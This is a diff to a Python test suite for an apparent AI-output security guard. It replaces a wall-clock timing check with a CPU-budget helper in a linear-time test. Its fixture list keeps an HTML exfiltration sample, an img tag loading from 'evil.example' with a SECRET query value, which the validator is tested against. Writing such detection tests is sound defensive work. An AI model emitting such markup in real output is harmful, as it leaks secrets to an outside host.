@@ -5,11 +5,10 @@ tag is live HTML; the scanner must read it too."""
 
 from __future__ import annotations
 
-import time
-
 import pytest
 
 from agentsec.middleware.validators import DangerousContentValidator, OutputGuard
+from tests.timing import cpu_budget
 
 _EXFIL = [
     "Done. <x a$b=\"<img src='//evil.example/x?d=SECRET'>\">",
@@ -80,10 +79,9 @@ def test_browser_name_inside_html_block_still_read():
 def test_every_lt_pass_is_linear(chunk):
     # The third pass reads a tag at every "<"; the overlapping reads must not go quadratic.
     text = chunk * 40_000
-    start = time.perf_counter()
-    OutputGuard.default(allowed_hosts=["ok.example"]).process(text)
-    # Linear takes ~2-5 s on a loaded CI runner; quadratic at this size takes minutes.
-    assert time.perf_counter() - start < 12, chunk
+    with cpu_budget(12, chunk):
+        OutputGuard.default(allowed_hosts=["ok.example"]).process(text)
+        # Linear takes ~2-5 s on a loaded CI runner; quadratic at this size takes minutes.
 
 
 def test_benign_markup_not_flagged():
